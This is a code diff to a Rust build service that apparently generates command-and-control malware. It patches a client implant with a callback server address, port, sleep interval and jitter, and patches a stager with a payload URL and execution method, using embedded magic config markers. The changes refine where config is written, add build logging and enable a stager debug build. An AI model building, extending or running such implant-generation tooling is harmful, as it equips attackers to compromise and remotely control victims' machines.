@@ -322,6 +322,8 @@ async fn run_background_build(build_id: i64, req: TriggerBuildRequest, db: sqlx:
 
     // 3. Patch Client
     log_accumulator.push_str("> Patching Client binary configuration...\n");
+    log_accumulator.push_str(&format!("  - Server: {}:{}\n", req.server_ip, req.server_port));
+    log_accumulator.push_str(&format!("  - Sleep: {}s ({}% jitter)\n", req.sleep_interval, req.jitter_pct));
     let client_json = serde_json::json!({
         "server_ip": req.server_ip,
         "server_port": req.server_port,
@@ -341,7 +343,18 @@ async fn run_background_build(build_id: i64, req: TriggerBuildRequest, db: sqlx:
     let mut client_bytes = tokio::fs::read(&client_template_path).await.map_err(|e| ApiError::Internal(e.to_string()))?;
     let client_magic = b"CUMSTER_CLI_CFG1";
     
-    if let Some(pos) = client_bytes.windows(client_magic.len()).position(|w| w == client_magic) {
+    let mut config_pos = None;
+    for (i, w) in client_bytes.windows(client_magic.len()).enumerate() {
+        if w == client_magic {
+            let after_magic = i + client_magic.len();
+            if after_magic + 16 <= client_bytes.len() && client_bytes[after_magic..after_magic+16].iter().all(|&b| b == 0) {
+                config_pos = Some(i);
+                break;
+            }
+        }
+    }
+    
+    if let Some(pos) = config_pos {
         let start = pos + client_magic.len();
         let payload_bytes = client_json.as_bytes();
         
@@ -378,7 +391,14 @@ async fn run_background_build(build_id: i64, req: TriggerBuildRequest, db: sqlx:
             log_accumulator.push_str("> Stager Template not found. Compiling fallback template...\n");
             update_progress("building", None, None, &log_accumulator).await;
 
-            let args = vec!["build".to_string(), "-p".into(), "stager".into(), "--release".into()];
+            let args = vec![
+                "build".to_string(),
+                "-p".into(),
+                "stager".into(),
+                "--release".into(),
+                "--config".into(),
+                "build.rustflags=[\"--cfg\", \"stager_debug\"]".into()
+            ];
             let out = Command::new("cargo")
                 .args(&args)
                 .current_dir(&workspace_root)
@@ -404,6 +424,8 @@ async fn run_background_build(build_id: i64, req: TriggerBuildRequest, db: sqlx:
 
         // 5. Patch Stager
         log_accumulator.push_str("> Patching Stager binary configuration...\n");
+        log_accumulator.push_str(&format!("  - Payload URL: {}\n", req.stager_url));
+        log_accumulator.push_str(&format!("  - Exec Method: {}\n", req.stager_exec));
         let stager_config_str = format!(
             "{}|{}|{}|{}|{}|{}|{}",
             req.stager_url,
@@ -418,7 +440,18 @@ async fn run_background_build(build_id: i64, req: TriggerBuildRequest, db: sqlx:
         let mut stager_bytes = tokio::fs::read(&stager_template_path).await.map_err(|e| ApiError::Internal(e.to_string()))?;
         let stager_magic = b"CUMSTER_STG_CFG1";
         
-        if let Some(pos) = stager_bytes.windows(stager_magic.len()).position(|w| w == stager_magic) {
+        let mut config_pos = None;
+        for (i, w) in stager_bytes.windows(stager_magic.len()).enumerate() {
+            if w == stager_magic {
+                let after_magic = i + stager_magic.len();
+                if after_magic + 16 <= stager_bytes.len() && stager_bytes[after_magic..after_magic+16].iter().all(|&b| b == 0) {
+                    config_pos = Some(i);
+                    break;
+                }
+            }
+        }
+        
+        if let Some(pos) = config_pos {
             let start = pos + stager_magic.len();
             let payload_bytes = stager_config_str.as_bytes();
             
